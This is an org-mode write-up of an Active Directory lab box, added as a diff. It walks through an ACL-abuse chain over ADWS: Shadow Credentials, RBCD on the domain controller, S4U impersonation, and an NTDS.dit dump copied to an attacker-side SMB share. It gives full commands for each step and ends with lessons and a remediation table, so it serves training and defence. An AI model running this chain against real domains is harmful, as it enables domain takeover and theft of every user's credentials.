@@ -1,0 +1,156 @@
+#+TITLE: Millennium
+#+AUTHOR:
+#+DATE: 2026-12-12
+#+OPTIONS: toc:2 num:t ^:nil
+#+STARTUP: showall
+
+* TL;DR
+A medium Active Directory lab, assumed breach against a hardened Millennium
+Corp. After a previous pentest the client locked the network down: SMB (445)
+and LDAP (389/636) are firewalled off. The twist is that *ADWS* (9389) is
+still open — LDAP wrapped in SOAP, same write primitives, different transport.
+So the classic tools fail for lack of transport, not privilege, and the whole
+ACL-abuse chain still runs over ADWS: Shadow Credentials on an intermediate
+user, RBCD on the DC, S4U impersonation, and an NTDS dump. Hardening the
+transport without fixing the ACLs is false security.
+
+* The chain
+#+begin_example
+tester  (assumed-breach; GenericAll on Sully)
+   │  Shadow Credentials via ADWS (msDS-KeyCredentialLink) → PKINIT
+   ▼
+Sully  (GenericWrite on the DC)
+   │  RBCD: add a computer, set it allowed-to-act on DC01$
+   ▼
+EVIL$  (S4U impersonation of ATHENA toward DC01)
+   │  evil-winrm (Kerberos)
+   ▼
+ATHENA on the DC → IFM dump of NTDS.dit → domain compromised
+#+end_example
+
+* Scope
+- Domain: =millennium.corp= · DC: =DC01.MILLENNIUM.CORP= · address =$ip=.
+- Starting creds: =tester:<snip>=.
+
+* The theme of the box
+Every technique that depends on LDAP/389 or SMB/445 is blocked by a
+host-based firewall. Only two paths remain viable:
+- ADWS (tcp/9389) — read and write AD objects
+- Kerberos (tcp/88) — tickets
+
+The classic tools fail for lack of transport, not privilege:
+
+| Tool attempted         | Transport needed     | Result on Millennium |
+|------------------------+----------------------+----------------------|
+| nxc ldap --bloodhound  | LDAP 389             | closed               |
+| nxc smb --shares       | SMB 445              | closed               |
+| net rpc password       | SMB 445 (IPC$)       | closed               |
+| targetedKerberoast.py  | LDAP 389             | closed               |
+| pywhisker.py           | LDAP 389 / LDAPS 636 | closed               |
+| SOAPHound / SOAPy      | ADWS 9389            | WORKS                |
+
+* Recon
+#+begin_src sh
+nmap -p- -T4 --min-rate 1000 $ip
+#+end_src
+
+Open: 53, 135, 139, 464, 3269, 3389, 5985, 9389 (ADWS) plus two high RPC
+ports. Absent: 389/636 (LDAP) and 445 (SMB) — remediated by the client. ADWS
+is LDAP encapsulated in SOAP: same power, different transport.
+
+* Enumeration via ADWS (SOAPHound)
+Collect BloodHound data without touching LDAP. In recent versions =ADWSOnly=
+is a deprecated alias of =Stealth=; the ADWS-only mode is required here
+because SMB is closed.
+
+#+begin_src sh
+pipx install git+https://github.com/j4s0nmo0n/Soaphound.py
+soaphound -d millennium.corp -u tester -p '<snip>' \
+  -dc DC01.MILLENNIUM.CORP --output-dir bloodhound -c Stealth
+#+end_src
+
+Key result: =tester= has *GenericAll* on =Sully=, and =Sully= has
+*GenericWrite* on the Domain Controller.
+
+* Privesc 1 — Shadow Credentials on Sully (via ADWS)
+=GenericAll= on =Sully= = the right to write =msDS-KeyCredentialLink=. Writing
+our own public key there makes the DC accept our private key as a valid
+credential for =Sully= via PKINIT — no crack (vs kerberoast), no password
+reset (vs =net rpc=), and it runs over ADWS, the only transport available.
+
+#+begin_src sh
+SOAPy millennium.corp/tester:'<snip>'@DC01.MILLENNIUM.CORP \
+  --shadow-creds add --shadow-target Sully
+# output: <file>.pfx + PFX password
+#+end_src
+
+TGT for =Sully= via PKINIT:
+
+#+begin_src sh
+python3 ~/tools/PKINITtools/gettgtpkinit.py \
+  millennium.corp/Sully -cert-pfx <file>.pfx -pfx-pass <pfxpass> \
+  -dc-ip $ip sully.ccache
+export KRB5CCNAME=sully.ccache
+#+end_src
+
+* Privesc 2 — RBCD on the Domain Controller
+=Sully= has =GenericWrite= on the DC → Resource-Based Constrained Delegation.
+Add a computer and mark it allowed to delegate toward =DC01$=:
+
+#+begin_src sh
+SOAPy millennium.corp/sully@DC01.MILLENNIUM.CORP -k \
+  --addcomputer 'EVIL$' --computer-pass '<snip>'
+SOAPy millennium.corp/Sully@DC01.MILLENNIUM.CORP -k \
+  --rbcd add --rbcd-source 'EVIL$' --rbcd-target 'DC01$'
+#+end_src
+
+* Privesc 3 — S4U impersonation of ATHENA
+Two critical details: *unset* the current ccache first, and use an uppercase
+*HTTP* SPN (evil-winrm is an HTTP service).
+
+#+begin_src sh
+unset KRB5CCNAME
+getST.py -spn HTTP/DC01.MILLENNIUM.CORP -impersonate ATHENA \
+  -dc-ip $ip 'millennium.corp/EVIL$:<snip>'
+export KRB5CCNAME='ATHENA@HTTP_DC01.MILLENNIUM.CORP@MILLENNIUM.CORP.ccache'
+#+end_src
+
+* Domain compromised — NTDS dump
+Shell via evil-winrm (Kerberos), then IFM to extract ntds.dit + SYSTEM. Since
+SMB toward the DC is blocked, exfiltrate to an attacker-side smbserver:
+
+#+begin_src sh
+# attacker
+smbserver.py share ./share -smb2support -username ross -password ross
+#+end_src
+
+#+begin_src powershell
+# on the DC via evil-winrm
+cmd /c ntdsutil "activate instance ntds" "ifm" ^
+  "create full C:\Users\ATHENA\ntds_backup" "quit" "quit"
+net use \\<attacker>\share ross /user:ross
+copy "C:\Users\ATHENA\ntds_backup\Active Directory\ntds.dit" \\<attacker>\share\
+copy "C:\Users\ATHENA\ntds_backup\registry\SYSTEM" \\<attacker>\share\
+#+end_src
+
+#+begin_src sh
+secretsdump.py -system SYSTEM -ntds ntds.dit LOCAL
+# → Administrator, krbtgt, every domain user
+#+end_src
+
+* Lessons
+- Closing SMB/LDAP is false security: ADWS exposes the same LDAP write
+  primitives, so the whole ACL-abuse chain stays viable until the ACLs
+  themselves are fixed. Hardening transport doesn't replace least privilege.
+- Shadow Credentials is the stealthiest of the three =GenericAll= routes — no
+  crack, no reset, just an added key-credential link.
+
+* Remediation
+| # | Finding                                         | Remediation                          |
+|---+-------------------------------------------------+--------------------------------------|
+| 1 | ADWS/9389 exposed and unmonitored               | Filter/monitor ADWS like LDAP        |
+| 2 | Weak ACL: tester GenericAll on Sully            | Least privilege on ACLs; audit graph |
+| 3 | msDS-KeyCredentialLink writes unmonitored       | Alert on changes to that attribute   |
+| 4 | Weak ACL: Sully GenericWrite on the DC          | No non-tier0 with write on the DC    |
+| 5 | RBCD configurable on the DC                     | Restrict who can write
+      msDS-AllowedToActOnBehalfOfOtherIdentity                                            |
